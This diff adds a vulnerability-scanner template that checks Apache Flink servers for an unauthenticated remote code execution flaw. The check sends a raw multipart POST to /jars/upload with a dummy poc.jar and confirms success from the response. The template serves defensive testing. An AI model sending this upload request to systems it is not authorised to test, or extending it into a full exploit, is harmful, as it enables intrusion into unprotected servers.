@@ -1,0 +1,44 @@
+id: apache-flink-unauth-rce
+name: Apache Flink - Remote Code Execution
+author: pikpikcu
+severity: critical
+description: Apache Flink contains an unauthenticated remote code execution vulnerability.
+tags:
+- apache
+- flink
+- rce
+- intrusive
+- unauth
+- vuln
+- nuclei
+references:
+- https://www.exploit-db.com/exploits/48978
+- https://adamc95.medium.com/apache-flink-1-9-x-part-1-set-up-5d85fd2770f3
+- https://github.com/LandGrey/flink-unauth-rce
+info:
+  cwe-id: CWE-94
+  cvss-score: 10
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H
+  imported-from: nuclei
+variables:
+  randstr: atJGPtXvb2c9ioCm
+requests:
+- raw:
+  - "POST /jars/upload HTTP/1.1\nHost: {{Host}}\nContent-Type: multipart/form-data;boundary=8ce4b16b22b58894aa86c421e8759df3\n\n--8ce4b16b22b58894aa86c421e8759df3\nContent-Disposition: form-data; name=\"jarfile\";filename=\"poc.jar\"\nContent-Type:application/octet-stream\n\n  atJGPtXvb2c9ioCm\n--8ce4b16b22b58894aa86c421e8759df3--"
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    part: header
+    words:
+    - application/json
+    case-insensitive: true
+  - type: word
+    condition: and
+    words:
+    - success
+    - _poc.jar
+  - type: status
+    status:
+    - 200
